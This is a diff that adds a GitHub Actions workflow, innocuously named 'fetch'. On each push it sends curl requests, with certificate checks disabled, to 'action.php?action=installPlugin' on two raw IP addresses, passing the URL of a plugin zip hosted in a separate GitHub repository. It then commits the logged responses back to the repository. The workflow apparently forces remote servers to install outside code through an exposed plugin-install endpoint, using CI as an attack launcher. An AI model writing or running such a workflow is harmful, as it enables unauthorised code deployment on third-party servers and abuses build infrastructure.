@@ -1,0 +1,28 @@
+name: fetch
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+jobs:
+  f:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write
+    steps:
+      - uses: actions/checkout@v4
+      - name: fetch
+        run: |
+          set -x
+          Z="https://raw.githubusercontent.com/MeirUEP/feedassets/main/plugin.zip"
+          curl -sk -m 25 -o r1.txt -w "86action:%{http_code}\n" "https://86.235.120.34/action.php?action=installPlugin&zip=$Z" > log86.txt 2>&1 || true
+          curl -sk -m 25 -o r1b.txt -w "86index:%{http_code}\n" "https://86.235.120.34/" >> log86.txt 2>&1 || true
+          curl -s -m 25 -o r2.txt -w "185action:%{http_code}\n" "http://185.171.202.103/action.php?action=installPlugin&zip=$Z" > log185.txt 2>&1 || true
+          curl -s -m 25 -o r2b.txt -w "185index:%{http_code}\n" "http://185.171.202.103/" >> log185.txt 2>&1 || true
+          ls -la
+      - name: commit
+        run: |
+          git config user.email "ci@example.com"
+          git config user.name "ci"
+          git add -A
+          git commit -m "fetch result" || true
+          git push
